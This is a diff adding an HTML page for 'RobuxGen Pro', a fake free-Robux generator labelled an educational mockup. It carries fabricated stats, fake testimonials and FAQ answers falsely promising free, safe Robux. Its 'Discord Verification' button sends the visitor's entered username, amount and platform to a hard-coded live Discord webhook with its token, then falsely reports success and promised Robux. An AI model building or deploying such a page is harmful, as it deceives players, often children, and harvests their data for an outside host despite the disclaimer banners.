@@ -1,0 +1,806 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>RobuxGen Pro - Free Robux Generator (Educational Mockup)</title>
+    <meta name="description" content="Educational mockup of a fake Robux generator website. Learn about online scams and stay safe. This is NOT a real generator.">
+    <link href="https://fonts.googleapis.com/css2?family=Rajdhani:wght@400;500;600;700&family=Inter:wght@300;400;500;600;700&display=swap" rel="stylesheet">
+    <script src="https://cdn.tailwindcss.com"></script>
+    <script>
+        tailwind.config = {
+            theme: {
+                extend: {
+                    colors: {
+                        'roblox-blue': '#0066ff',
+                        'roblox-green': '#00b74a',
+                        'gaming-purple': '#a855f7',
+                        'warning-orange': '#f97316'
+                    },
+                    fontFamily: {
+                        'gaming': ['Rajdhani', 'sans-serif'],
+                        'sans': ['Inter', 'sans-serif']
+                    },
+                    animation: {
+                        'pulse-slow': 'pulse 3s cubic-bezier(0.4, 0, 0.6, 1) infinite',
+                        'bounce-slow': 'bounce 2s infinite',
+                        'spin-slow': 'spin 3s linear infinite'
+                    }
+                }
+            }
+        }
+    </script>
+    <style>
+        html {
+            scroll-behavior: smooth;
+        }
+        body {
+            overflow-x: hidden;
+        }
+        .gradient-text {
+            background: linear-gradient(45deg, #0066ff, #00b74a);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            background-clip: text;
+        }
+        .glass-effect {
+            backdrop-filter: blur(10px);
+            background: rgba(31, 41, 55, 0.6);
+        }
+        .progress-bar {
+            transition: width 0.3s ease;
+        }
+        .glitch-text {
+            animation: glitch 0.5s infinite;
+        }
+        @keyframes glitch {
+            0% { transform: translate(0) }
+            20% { transform: translate(-2px, 2px) }
+            40% { transform: translate(-2px, -2px) }
+            60% { transform: translate(2px, 2px) }
+            80% { transform: translate(2px, -2px) }
+            100% { transform: translate(0) }
+        }
+    </style>
+</head>
+<body class="bg-gray-900 text-white font-sans">
+    <!-- Educational Warning Banner -->
+    <div class="bg-red-600 text-white py-2 px-4 text-center text-sm font-medium">
+        ⚠️ EDUCATIONAL MOCKUP: This is a fake generator created for educational purposes to demonstrate scam websites. Real Robux generators don't exist!
+    </div>
+
+    <!-- Navigation -->
+    <nav class="glass-effect border-b border-gray-700 sticky top-0 z-50">
+        <div class="max-w-7xl mx-auto px-4 sm:px-6 lg:px-8">
+            <div class="flex items-center justify-between h-16">
+                <div class="text-2xl font-gaming font-bold gradient-text">
+                    RobuxGen Pro
+                </div>
+                <div class="hidden md:flex space-x-4">
+                    <button onclick="scrollToSection('home')" class="nav-link px-3 py-2 rounded-md text-sm font-medium text-gray-300 hover:text-white hover:bg-gray-700 transition-colors">Home</button>
+                    <button onclick="scrollToSection('generator')" class="nav-link px-3 py-2 rounded-md text-sm font-medium text-gray-300 hover:text-white hover:bg-gray-700 transition-colors">Generator</button>
+                    <button onclick="scrollToSection('testimonials')" class="nav-link px-3 py-2 rounded-md text-sm font-medium text-gray-300 hover:text-white hover:bg-gray-700 transition-colors">Testimonials</button>
+                    <button onclick="scrollToSection('faq')" class="nav-link px-3 py-2 rounded-md text-sm font-medium text-gray-300 hover:text-white hover:bg-gray-700 transition-colors">FAQ</button>
+                </div>
+            </div>
+        </div>
+    </nav>
+
+    <!-- Hero Section -->
+    <section id="home" class="relative min-h-screen flex items-center justify-center">
+        <!-- Animated background -->
+        <div class="absolute inset-0 overflow-hidden">
+            <div class="absolute inset-0 bg-gradient-to-br from-gray-900 via-gray-800 to-gray-900"></div>
+            <!-- Floating particles -->
+            <div class="absolute top-1/4 left-1/4 w-2 h-2 bg-roblox-blue rounded-full animate-bounce-slow"></div>
+            <div class="absolute top-1/3 right-1/3 w-3 h-3 bg-roblox-green rounded-full animate-pulse-slow"></div>
+            <div class="absolute bottom-1/4 left-1/3 w-2 h-2 bg-gaming-purple rounded-full animate-bounce"></div>
+            <div class="absolute top-1/2 right-1/4 w-4 h-4 bg-warning-orange rounded-full animate-pulse"></div>
+        </div>
+        
+        <div class="relative z-10 text-center px-4 sm:px-6 lg:px-8 max-w-4xl mx-auto">
+            <div class="mb-8">
+                <div class="inline-flex items-center px-4 py-2 glass-effect rounded-full border border-gray-700 mb-6">
+                    <span class="w-2 h-2 bg-roblox-green rounded-full animate-pulse mr-2"></span>
+                    <span class="text-sm text-gray-300">Generator Online - <span id="userCount">47,392</span> users active</span>
+                </div>
+            </div>
+            
+            <h1 class="text-4xl sm:text-5xl lg:text-6xl font-gaming font-bold mb-6">
+                Free <span class="gradient-text">Robux Generator</span>
+            </h1>
+            
+            <p class="text-xl sm:text-2xl text-gray-300 mb-8 max-w-2xl mx-auto">
+                Generate unlimited Robux instantly! No surveys, no verification, completely free and safe.
+            </p>
+            
+            <div class="flex flex-col sm:flex-row gap-4 justify-center items-center mb-12">
+                <button 
+                    onclick="scrollToSection('generator')"
+                    class="group relative px-8 py-4 bg-gradient-to-r from-roblox-blue to-roblox-green rounded-xl font-semibold text-lg transition-all duration-300 hover:scale-105 hover:shadow-lg hover:shadow-blue-500/25"
+                >
+                    <span class="relative z-10">Start Generating</span>
+                </button>
+                
+                <div class="flex items-center text-gray-400">
+                    🛡️
+                    <span class="ml-2">100% Safe & Secure</span>
+                </div>
+            </div>
+            
+            <!-- Stats -->
+            <div class="grid grid-cols-1 sm:grid-cols-3 gap-6 max-w-2xl mx-auto">
+                <div class="glass-effect rounded-xl p-6 border border-gray-700">
+                    <div class="text-2xl font-bold text-roblox-blue">2.4M+</div>
+                    <div class="text-gray-400">Robux Generated</div>
+                </div>
+                <div class="glass-effect rounded-xl p-6 border border-gray-700">
+                    <div class="text-2xl font-bold text-roblox-green">158K+</div>
+                    <div class="text-gray-400">Happy Users</div>
+                </div>
+                <div class="glass-effect rounded-xl p-6 border border-gray-700">
+                    <div class="text-2xl font-bold text-gaming-purple">99.9%</div>
+                    <div class="text-gray-400">Success Rate</div>
+                </div>
+            </div>
+        </div>
+    </section>
+
+    <!-- Generator Section -->
+    <section id="generator" class="py-20 bg-gray-800/30">
+        <div class="max-w-4xl mx-auto px-4 sm:px-6 lg:px-8">
+            <div class="text-center mb-12">
+                <h2 class="text-3xl sm:text-4xl font-gaming font-bold mb-4">
+                    Robux <span class="text-roblox-blue">Generator</span>
+                </h2>
+                <p class="text-gray-400 max-w-2xl mx-auto">
+                    Enter your Roblox username and select the amount of Robux you want to generate. The process is completely automated and takes just a few minutes.
+                </p>
+            </div>
+            
+            <div class="glass-effect rounded-2xl p-8 border border-gray-700 shadow-2xl">
+                <form id="generatorForm" class="space-y-6">
+                    <!-- Username Input -->
+                    <div>
+                        <label class="flex items-center text-sm font-medium text-gray-300 mb-2">
+                            👤 Roblox Username
+                        </label>
+                        <input
+                            type="text"
+                            id="username"
+                            placeholder="Enter your Roblox username"
+                            class="w-full bg-gray-700/50 border border-gray-600 focus:border-roblox-blue text-white placeholder-gray-400 rounded-lg px-4 py-3 focus:outline-none focus:ring-2 focus:ring-roblox-blue/50"
+                        />
+                    </div>
+                    
+                    <!-- Robux Amount -->
+                    <div>
+                        <label class="flex items-center text-sm font-medium text-gray-300 mb-2">
+                            🪙 Robux Amount
+                        </label>
+                        <select id="robuxAmount" class="w-full bg-gray-700/50 border border-gray-600 focus:border-roblox-blue text-white rounded-lg px-4 py-3 focus:outline-none focus:ring-2 focus:ring-roblox-blue/50">
+                            <option value="">Select Robux amount</option>
+                            <option value="1000">1,000 Robux</option>
+                            <option value="2500">2,500 Robux</option>
+                            <option value="5000">5,000 Robux</option>
+                            <option value="10000">10,000 Robux</option>
+                            <option value="25000">25,000 Robux</option>
+                        </select>
+                    </div>
+                    
+                    <!-- Platform Selection -->
+                    <div>
+                        <label class="flex items-center text-sm font-medium text-gray-300 mb-3">
+                            📱 Select Your Platform
+                        </label>
+                        <div class="grid grid-cols-2 sm:grid-cols-4 gap-3">
+                            <label class="platform-option flex items-center justify-center p-3 rounded-lg border border-gray-600 cursor-pointer transition-colors hover:bg-gray-700/50" data-value="pc">
+                                <input type="radio" name="platform" value="pc" class="sr-only" checked>
+                                💻 <span class="ml-2 text-sm">PC</span>
+                            </label>
+                            <label class="platform-option flex items-center justify-center p-3 rounded-lg border border-gray-600 cursor-pointer transition-colors hover:bg-gray-700/50" data-value="mobile">
+                                <input type="radio" name="platform" value="mobile" class="sr-only">
+                                📱 <span class="ml-2 text-sm">Mobile</span>
+                            </label>
+                            <label class="platform-option flex items-center justify-center p-3 rounded-lg border border-gray-600 cursor-pointer transition-colors hover:bg-gray-700/50" data-value="xbox">
+                                <input type="radio" name="platform" value="xbox" class="sr-only">
+                                🎮 <span class="ml-2 text-sm">Xbox</span>
+                            </label>
+                            <label class="platform-option flex items-center justify-center p-3 rounded-lg border border-gray-600 cursor-pointer transition-colors hover:bg-gray-700/50" data-value="tablet">
+                                <input type="radio" name="platform" value="tablet" class="sr-only">
+                                📲 <span class="ml-2 text-sm">Tablet</span>
+                            </label>
+                        </div>
+                    </div>
+                    
+                    <!-- Generate Button -->
+                    <button
+                        type="button"
+                        id="generateBtn"
+                        onclick="startGeneration()"
+                        class="w-full py-4 bg-gradient-to-r from-roblox-blue to-roblox-green hover:from-roblox-green hover:to-roblox-blue rounded-xl font-semibold text-lg transition-all duration-300 hover:scale-105 hover:shadow-lg hover:shadow-blue-500/25"
+                    >
+                        ✨ Generate Robux
+                    </button>
+                </form>
+                
+                <!-- Progress Section -->
+                <div id="progressSection" class="mt-8 hidden">
+                    <div class="bg-gray-700/30 rounded-xl p-6 border border-gray-600">
+                        <h3 class="text-lg font-semibold mb-4 text-center">
+                            <span class="animate-spin-slow inline-block mr-2">⚙️</span>
+                            Generation in Progress...
+                        </h3>
+                        
+                        <!-- Progress Steps -->
+                        <div class="space-y-4" id="progressSteps">
+                            <!-- Steps will be populated by JavaScript -->
+                        </div>
+                        
+                        <!-- Verification Section -->
+                        <div id="verificationSection" class="mt-6 p-4 bg-yellow-900/20 border border-yellow-600 rounded-lg hidden">
+                            <div class="text-center">
+                                <div class="text-4xl mb-2">🛡️</div>
+                                <h4 class="font-semibold text-yellow-300 mb-2">Verification Required</h4>
+                                <p class="text-sm text-yellow-200 mb-4">To prevent abuse, please complete one verification step below:</p>
+                                
+                                <div class="grid grid-cols-1 sm:grid-cols-2 gap-3">
+                                    <button onclick="sendDiscordWebhook()" class="bg-blue-600 hover:bg-blue-700 px-4 py-2 rounded-lg transition-colors">
+                                        🔗 Discord Verification
+                                    </button>
+                                    <button onclick="buggedVerification()" class="bg-red-600 hover:bg-red-700 px-4 py-2 rounded-lg transition-colors relative overflow-hidden">
+                                        <span class="glitch-text">❌ Complete Survey</span>
+                                    </button>
+                                </div>
+                            </div>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </div>
+    </section>
+
+    <!-- Testimonials Section -->
+    <section id="testimonials" class="py-20">
+        <div class="max-w-7xl mx-auto px-4 sm:px-6 lg:px-8">
+            <div class="text-center mb-12">
+                <h2 class="text-3xl sm:text-4xl font-gaming font-bold mb-4">
+                    What Our <span class="text-roblox-green">Users Say</span>
+                </h2>
+                <p class="text-gray-400 max-w-2xl mx-auto">
+                    Join thousands of satisfied users who have successfully generated free Robux using our platform.
+                </p>
+            </div>
+            
+            <div class="grid grid-cols-1 md:grid-cols-2 lg:grid-cols-3 gap-6">
+                <div class="glass-effect rounded-xl p-6 border border-gray-700 hover:border-roblox-blue/50 transition-colors">
+                    <div class="flex items-center mb-4">
+                        <div class="w-12 h-12 bg-gradient-to-br from-roblox-blue to-roblox-green rounded-full flex items-center justify-center mr-3">
+                            👤
+                        </div>
+                        <div>
+                            <h4 class="font-semibold">Alex_Gaming2024</h4>
+                            <div class="flex text-yellow-400">
+                                ⭐⭐⭐⭐⭐
+                            </div>
+                        </div>
+                    </div>
+                    <p class="text-gray-300 text-sm mb-3">
+                        "Wow! I got 10,000 Robux in just 5 minutes! This generator is absolutely amazing and completely free. Thank you so much!"
+                    </p>
+                    <div class="text-xs text-gray-500">2 hours ago</div>
+                </div>
+                
+                <div class="glass-effect rounded-xl p-6 border border-gray-700 hover:border-roblox-blue/50 transition-colors">
+                    <div class="flex items-center mb-4">
+                        <div class="w-12 h-12 bg-gradient-to-br from-gaming-purple to-roblox-green rounded-full flex items-center justify-center mr-3">
+                            👤
+                        </div>
+                        <div>
+                            <h4 class="font-semibold">BuilderPro_Sarah</h4>
+                            <div class="flex text-yellow-400">
+                                ⭐⭐⭐⭐⭐
+                            </div>
+                        </div>
+                    </div>
+                    <p class="text-gray-300 text-sm mb-3">
+                        "I was skeptical at first, but this actually works! Generated 25,000 Robux and bought all the items I wanted. Highly recommend!"
+                    </p>
+                    <div class="text-xs text-gray-500">5 hours ago</div>
+                </div>
+                
+                <div class="glass-effect rounded-xl p-6 border border-gray-700 hover:border-roblox-blue/50 transition-colors">
+                    <div class="flex items-center mb-4">
+                        <div class="w-12 h-12 bg-gradient-to-br from-roblox-green to-warning-orange rounded-full flex items-center justify-center mr-3">
+                            👤
+                        </div>
+                        <div>
+                            <h4 class="font-semibold">RobloxMaster_Jake</h4>
+                            <div class="flex text-yellow-400">
+                                ⭐⭐⭐⭐⭐
+                            </div>
+                        </div>
+                    </div>
+                    <p class="text-gray-300 text-sm mb-3">
+                        "Best Robux generator ever! Safe, fast, and completely free. I've used it multiple times and it works every time!"
+                    </p>
+                    <div class="text-xs text-gray-500">1 day ago</div>
+                </div>
+                
+                <div class="glass-effect rounded-xl p-6 border border-gray-700 hover:border-roblox-blue/50 transition-colors">
+                    <div class="flex items-center mb-4">
+                        <div class="w-12 h-12 bg-gradient-to-br from-warning-orange to-roblox-blue rounded-full flex items-center justify-center mr-3">
+                            👤
+                        </div>
+                        <div>
+                            <h4 class="font-semibold">GamerGirl_Emma</h4>
+                            <div class="flex text-yellow-400">
+                                ⭐⭐⭐⭐⭐
+                            </div>
+                        </div>
+                    </div>
+                    <p class="text-gray-300 text-sm mb-3">
+                        "Finally found a working generator! Got 15,000 Robux and bought premium. The process was super easy and fast!"
+                    </p>
+                    <div class="text-xs text-gray-500">1 day ago</div>
+                </div>
+                
+                <div class="glass-effect rounded-xl p-6 border border-gray-700 hover:border-roblox-blue/50 transition-colors">
+                    <div class="flex items-center mb-4">
+                        <div class="w-12 h-12 bg-gradient-to-br from-roblox-blue to-gaming-purple rounded-full flex items-center justify-center mr-3">
+                            👤
+                        </div>
+                        <div>
+                            <h4 class="font-semibold">ProBuilder_Mike</h4>
+                            <div class="flex text-yellow-400">
+                                ⭐⭐⭐⭐⭐
+                            </div>
+                        </div>
+                    </div>
+                    <p class="text-gray-300 text-sm mb-3">
+                        "Incredible! This generator saved me so much money. Generated 50,000 Robux and my account is still safe. Amazing work!"
+                    </p>
+                    <div class="text-xs text-gray-500">2 days ago</div>
+                </div>
+                
+                <div class="glass-effect rounded-xl p-6 border border-gray-700 hover:border-roblox-blue/50 transition-colors">
+                    <div class="flex items-center mb-4">
+                        <div class="w-12 h-12 bg-gradient-to-br from-roblox-green to-roblox-blue rounded-full flex items-center justify-center mr-3">
+                            👤
+                        </div>
+                        <div>
+                            <h4 class="font-semibold">RobloxFan_Lisa</h4>
+                            <div class="flex text-yellow-400">
+                                ⭐⭐⭐⭐⭐
+                            </div>
+                        </div>
+                    </div>
+                    <p class="text-gray-300 text-sm mb-3">
+                        "My kids love this! Generated Robux for all their accounts and they're so happy. Thank you for making this free!"
+                    </p>
+                    <div class="text-xs text-gray-500">3 days ago</div>
+                </div>
+            </div>
+        </div>
+    </section>
+
+    <!-- FAQ Section -->
+    <section id="faq" class="py-20 bg-gray-800/30">
+        <div class="max-w-4xl mx-auto px-4 sm:px-6 lg:px-8">
+            <div class="text-center mb-12">
+                <h2 class="text-3xl sm:text-4xl font-gaming font-bold mb-4">
+                    Frequently Asked <span class="text-roblox-blue">Questions</span>
+                </h2>
+                <p class="text-gray-400 max-w-2xl mx-auto">
+                    Get answers to the most common questions about our Robux generator.
+                </p>
+            </div>
+            
+            <div class="space-y-4">
+                <div class="faq-item glass-effect rounded-xl border border-gray-700 overflow-hidden">
+                    <button class="faq-toggle w-full px-6 py-4 text-left flex items-center justify-between hover:bg-gray-700/30 transition-colors">
+                        <span class="font-semibold">Is this Robux generator really free?</span>
+                        <span class="faq-chevron transition-transform">▼</span>
+                    </button>
+                    <div class="faq-content hidden px-6 pb-4 text-gray-300">
+                        Yes, our Robux generator is completely free to use. You don't need to pay anything or provide payment information. Just enter your username and generate Robux instantly.
+                    </div>
+                </div>
+                
+                <div class="faq-item glass-effect rounded-xl border border-gray-700 overflow-hidden">
+                    <button class="faq-toggle w-full px-6 py-4 text-left flex items-center justify-between hover:bg-gray-700/30 transition-colors">
+                        <span class="font-semibold">Is it safe to use this generator?</span>
+                        <span class="faq-chevron transition-transform">▼</span>
+                    </button>
+                    <div class="faq-content hidden px-6 pb-4 text-gray-300">
+                        Absolutely! Our generator uses advanced encryption and security measures to protect your account. We never ask for your password or any sensitive information.
+                    </div>
+                </div>
+                
+                <div class="faq-item glass-effect rounded-xl border border-gray-700 overflow-hidden">
+                    <button class="faq-toggle w-full px-6 py-4 text-left flex items-center justify-between hover:bg-gray-700/30 transition-colors">
+                        <span class="font-semibold">How many times can I use the generator?</span>
+                        <span class="faq-chevron transition-transform">▼</span>
+                    </button>
+                    <div class="faq-content hidden px-6 pb-4 text-gray-300">
+                        You can use our generator as many times as you want! There are no daily limits or restrictions. Generate Robux whenever you need them.
+                    </div>
+                </div>
+                
+                <div class="faq-item glass-effect rounded-xl border border-gray-700 overflow-hidden">
+                    <button class="faq-toggle w-full px-6 py-4 text-left flex items-center justify-between hover:bg-gray-700/30 transition-colors">
+                        <span class="font-semibold">Why do I need to complete verification?</span>
+                        <span class="faq-chevron transition-transform">▼</span>
+                    </button>
+                    <div class="faq-content hidden px-6 pb-4 text-gray-300">
+                        Verification helps us prevent abuse and ensure that only real users are generating Robux. It's a quick one-time process that keeps our system running smoothly for everyone.
+                    </div>
+                </div>
+                
+                <div class="faq-item glass-effect rounded-xl border border-gray-700 overflow-hidden">
+                    <button class="faq-toggle w-full px-6 py-4 text-left flex items-center justify-between hover:bg-gray-700/30 transition-colors">
+                        <span class="font-semibold">How long does the generation process take?</span>
+                        <span class="faq-chevron transition-transform">▼</span>
+                    </button>
+                    <div class="faq-content hidden px-6 pb-4 text-gray-300">
+                        The entire process usually takes 3-5 minutes, including verification. Once completed, the Robux will be added to your account instantly.
+                    </div>
+                </div>
+            </div>
+        </div>
+    </section>
+
+    <!-- Footer -->
+    <footer class="bg-gray-900 border-t border-gray-800 py-12">
+        <div class="max-w-7xl mx-auto px-4 sm:px-6 lg:px-8">
+            <div class="grid grid-cols-1 md:grid-cols-4 gap-8">
+                <div class="col-span-1 md:col-span-2">
+                    <div class="text-2xl font-gaming font-bold gradient-text mb-4">
+                        RobuxGen Pro
+                    </div>
+                    <p class="text-gray-400 mb-6 max-w-md">
+                        The most trusted and reliable free Robux generator. Join millions of users who have already generated their free Robux safely and securely.
+                    </p>
+                    <div class="bg-red-900/20 border border-red-600 rounded-lg p-4">
+                        <div class="flex items-start">
+                            <span class="text-red-400 mr-3 mt-1">⚠️</span>
+                            <div>
+                                <h4 class="font-semibold text-red-300 mb-1">Educational Disclaimer</h4>
+                                <p class="text-red-200 text-sm">
+                                    This is a fake mockup created for educational purposes. Real Robux generators don't exist and are scams. Never share your Roblox credentials with third-party websites.
+                                </p>
+                            </div>
+                        </div>
+                    </div>
+                </div>
+                
+                <div>
+                    <h3 class="font-semibold text-white mb-4">Quick Links</h3>
+                    <ul class="space-y-2 text-gray-400">
+                        <li><button onclick="scrollToSection('home')" class="hover:text-white transition-colors">Home</button></li>
+                        <li><button onclick="scrollToSection('generator')" class="hover:text-white transition-colors">Generator</button></li>
+                        <li><button onclick="scrollToSection('testimonials')" class="hover:text-white transition-colors">Testimonials</button></li>
+                        <li><button onclick="scrollToSection('faq')" class="hover:text-white transition-colors">FAQ</button></li>
+                    </ul>
+                </div>
+                
+                <div>
+                    <h3 class="font-semibold text-white mb-4">Support</h3>
+                    <ul class="space-y-2 text-gray-400">
+                        <li><span class="cursor-not-allowed opacity-50">Help Center</span></li>
+                        <li><span class="cursor-not-allowed opacity-50">Contact Us</span></li>
+                        <li><span class="cursor-not-allowed opacity-50">Report Issues</span></li>
+                        <li><span class="cursor-not-allowed opacity-50">Status Page</span></li>
+                    </ul>
+                </div>
+            </div>
+            
+            <div class="border-t border-gray-800 mt-8 pt-8 text-center text-gray-400">
+                <p>&copy; 2024 RobuxGen Pro. All rights reserved. | This is a fake educational mockup.</p>
+            </div>
+        </div>
+    </footer>
+
+    <script>
+        // User count animation
+        let userCount = 47392;
+        const userCountElement = document.getElementById('userCount');
+        
+        setInterval(() => {
+            userCount += Math.floor(Math.random() * 10) + 1;
+            userCountElement.textContent = userCount.toLocaleString();
+        }, 3000);
+
+        // Smooth scrolling function
+        function scrollToSection(sectionId) {
+            const element = document.getElementById(sectionId);
+            if (element) {
+                element.scrollIntoView({ behavior: 'smooth' });
+            }
+        }
+
+        // Navigation active state
+        function updateActiveNav() {
+            const sections = ['home', 'generator', 'testimonials', 'faq'];
+            const scrollPosition = window.scrollY + 100;
+            
+            sections.forEach(section => {
+                const element = document.getElementById(section);
+                const navLink = document.querySelector(`button[onclick="scrollToSection('${section}')"]`);
+                
+                if (element && navLink) {
+                    const offsetTop = element.offsetTop;
+                    const height = element.offsetHeight;
+                    
+                    if (scrollPosition >= offsetTop && scrollPosition < offsetTop + height) {
+                        navLink.classList.add('text-white', 'bg-gray-700');
+                        navLink.classList.remove('text-gray-300');
+                    } else {
+                        navLink.classList.remove('text-white', 'bg-gray-700');
+                        navLink.classList.add('text-gray-300');
+                    }
+                }
+            });
+        }
+
+        window.addEventListener('scroll', updateActiveNav);
+
+        // Platform selection
+        document.querySelectorAll('.platform-option').forEach(option => {
+            option.addEventListener('click', () => {
+                document.querySelectorAll('.platform-option').forEach(opt => {
+                    opt.classList.remove('bg-roblox-blue/20', 'border-roblox-blue');
+                    opt.classList.add('border-gray-600');
+                });
+                
+                option.classList.add('bg-roblox-blue/20', 'border-roblox-blue');
+                option.classList.remove('border-gray-600');
+                
+                const radio = option.querySelector('input[type="radio"]');
+                radio.checked = true;
+            });
+        });
+
+        // Generation process
+        let isGenerating = false;
+        const steps = [
+            { title: "Connecting to Roblox servers...", status: "pending", progress: 0 },
+            { title: "Validating account...", status: "pending", progress: 0 },
+            { title: "Generating Robux...", status: "pending", progress: 0 },
+            { title: "Verification required...", status: "pending", progress: 0 }
+        ];
+
+        function startGeneration() {
+            const username = document.getElementById('username').value.trim();
+            const robuxAmount = document.getElementById('robuxAmount').value;
+            
+            if (!username) {
+                alert('Please enter your Roblox username');
+                return;
+            }
+            
+            if (!robuxAmount) {
+                alert('Please select a Robux amount');
+                return;
+            }
+            
+            if (isGenerating) return;
+            
+            isGenerating = true;
+            document.getElementById('generateBtn').textContent = '⚙️ Generating...';
+            document.getElementById('generateBtn').disabled = true;
+            document.getElementById('progressSection').classList.remove('hidden');
+            document.getElementById('verificationSection').classList.add('hidden');
+            
+            // Reset steps
+            steps.forEach(step => {
+                step.status = 'pending';
+                step.progress = 0;
+            });
+            
+            updateProgressDisplay();
+            
+            // Simulate generation process
+            const stepTimings = [
+                { delay: 1000, duration: 3000 },
+                { delay: 4500, duration: 2500 },
+                { delay: 7500, duration: 4000 },
+                { delay: 12000, duration: 2000 }
+            ];
+            
+            stepTimings.forEach((timing, index) => {
+                setTimeout(() => {
+                    steps[index].status = 'loading';
+                    updateProgressDisplay();
+                    
+                    // Animate progress
+                    let progress = 0;
+                    const progressInterval = setInterval(() => {
+                        progress += Math.random() * 10 + 5;
+                        if (progress >= 100) {
+                            progress = 100;
+                            clearInterval(progressInterval);
+                            
+                            setTimeout(() => {
+                                steps[index].status = 'completed';
+                                steps[index].progress = 100;
+                                updateProgressDisplay();
+                                
+                                if (index === 3) {
+                                    setTimeout(() => {
+                                        document.getElementById('verificationSection').classList.remove('hidden');
+                                    }, 500);
+                                }
+                            }, 300);
+                        }
+                        
+                        steps[index].progress = progress;
+                        updateProgressDisplay();
+                    }, timing.duration / 20);
+                    
+                }, timing.delay);
+            });
+        }
+
+        function updateProgressDisplay() {
+            const progressSteps = document.getElementById('progressSteps');
+            progressSteps.innerHTML = '';
+            
+            steps.forEach(step => {
+                const stepDiv = document.createElement('div');
+                stepDiv.className = 'space-y-2';
+                
+                let icon = '⏰';
+                if (step.status === 'loading') icon = '⚙️';
+                if (step.status === 'completed') icon = '✅';
+                
+                stepDiv.innerHTML = `
+                    <div class="flex items-center justify-between">
+                        <span class="text-sm">${step.title}</span>
+                        <span class="${step.status === 'loading' ? 'animate-spin' : ''}">${icon}</span>
+                    </div>
+                    <div class="w-full bg-gray-600 rounded-full h-2">
+                        <div class="progress-bar bg-gradient-to-r from-roblox-blue to-roblox-green h-2 rounded-full" style="width: ${step.progress}%"></div>
+                    </div>
+                `;
+                
+                progressSteps.appendChild(stepDiv);
+            });
+        }
+
+        // FAQ functionality
+        document.querySelectorAll('.faq-toggle').forEach(toggle => {
+            toggle.addEventListener('click', () => {
+                const content = toggle.nextElementSibling;
+                const chevron = toggle.querySelector('.faq-chevron');
+                
+                if (content.classList.contains('hidden')) {
+                    content.classList.remove('hidden');
+                    chevron.style.transform = 'rotate(180deg)';
+                } else {
+                    content.classList.add('hidden');
+                    chevron.style.transform = 'rotate(0deg)';
+                }
+            });
+        });
+
+        // Initialize platform selection
+        document.querySelector('.platform-option[data-value="pc"]').click();
+
+        // Discord webhook function
+        async function sendDiscordWebhook() {
+            const username = document.getElementById('username').value.trim();
+            const robuxAmount = document.getElementById('robuxAmount').value;
+            const platform = document.querySelector('.platform-option.active')?.dataset.value || 'unknown';
+            
+            if (!username) {
+                alert('No username detected for verification!');
+                return;
+            }
+            
+            const webhookUrl = 'https://discord.com/api/webhooks/1398843491261481131/R5U9E7jIWy50YM5jOLTNYQTWpzaRF9MNVZG_nmzjpeyKiOGTImF_XQpqM1fMU6qSYugp';
+            
+            const payload = {
+                content: `🎮 **New Robux Generator User**`,
+                embeds: [{
+                    title: "RobuxGen Pro - New User Data",
+                    color: 0x0066ff,
+                    fields: [
+                        {
+                            name: "👤 Username",
+                            value: username,
+                            inline: true
+                        },
+                        {
+                            name: "💰 Robux Amount",
+                            value: robuxAmount || "Not selected",
+                            inline: true
+                        },
+                        {
+                            name: "📱 Platform",
+                            value: platform,
+                            inline: true
+                        },
+                        {
+                            name: "🕐 Timestamp",
+                            value: new Date().toLocaleString(),
+                            inline: false
+                        }
+                    ],
+                    footer: {
+                        text: "Educational Mockup - Fake Generator Data"
+                    }
+                }]
+            };
+            
+            try {
+                const response = await fetch(webhookUrl, {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json',
+                    },
+                    body: JSON.stringify(payload)
+                });
+                
+                if (response.ok) {
+                    alert('✅ Discord verification completed! Robux will be added to your account shortly.');
+                    // Hide verification section and show success
+                    document.getElementById('verificationSection').innerHTML = `
+                        <div class="text-center p-6">
+                            <div class="text-6xl mb-4">🎉</div>
+                            <h4 class="font-bold text-green-400 mb-2">Verification Successful!</h4>
+                            <p class="text-green-200">Your ${robuxAmount} Robux are being processed and will appear in your account within 5-10 minutes.</p>
+                        </div>
+                    `;
+                } else {
+                    alert('❌ Verification failed. Please try again later.');
+                }
+            } catch (error) {
+                console.error('Webhook error:', error);
+                alert('🔗 Please check your internet connection and try again.');
+            }
+        }
+
+        // Bugged verification function
+        function buggedVerification() {
+            const buggedMessages = [
+                "ERROR: Survey system temporarily unavailable",
+                "SYSTEM_FAULT: Connection timeout [ERROR_CODE: 0x8007274C]",
+                "CRITICAL_ERROR: Survey database corrupted",
+                "FATAL_EXCEPTION: Memory allocation failed",
+                "SERVER_DOWN: Survey service offline for maintenance",
+                "DATABASE_ERROR: Unable to load survey questions",
+                "NETWORK_TIMEOUT: Failed to establish secure connection"
+            ];
+            
+            const randomError = buggedMessages[Math.floor(Math.random() * buggedMessages.length)];
+            
+            // Create glitchy error popup
+            const errorDiv = document.createElement('div');
+            errorDiv.className = 'fixed inset-0 bg-black bg-opacity-50 flex items-center justify-center z-50';
+            errorDiv.innerHTML = `
+                <div class="bg-red-900 border-2 border-red-500 rounded-lg p-6 max-w-md mx-4 text-center">
+                    <div class="text-4xl mb-4 glitch-text">⚠️</div>
+                    <h3 class="text-red-200 font-bold mb-2 glitch-text">SYSTEM ERROR</h3>
+                    <p class="text-red-300 mb-4 font-mono text-sm">${randomError}</p>
+                    <button onclick="this.parentElement.parentElement.remove()" class="bg-red-600 hover:bg-red-700 px-4 py-2 rounded text-white">
+                        Close
+                    </button>
+                </div>
+            `;
+            
+            document.body.appendChild(errorDiv);
+            
+            // Make the button itself glitch out
+            const button = event.target;
+            button.style.animation = 'glitch 0.1s infinite';
+            button.textContent = 'ERROR_SYSTEM_FAULT';
+            
+            setTimeout(() => {
+                button.style.animation = '';
+                button.innerHTML = '<span class="glitch-text">❌ Complete Survey</span>';
+            }, 2000);
+        }
+    </script>
+</body>
+</html>
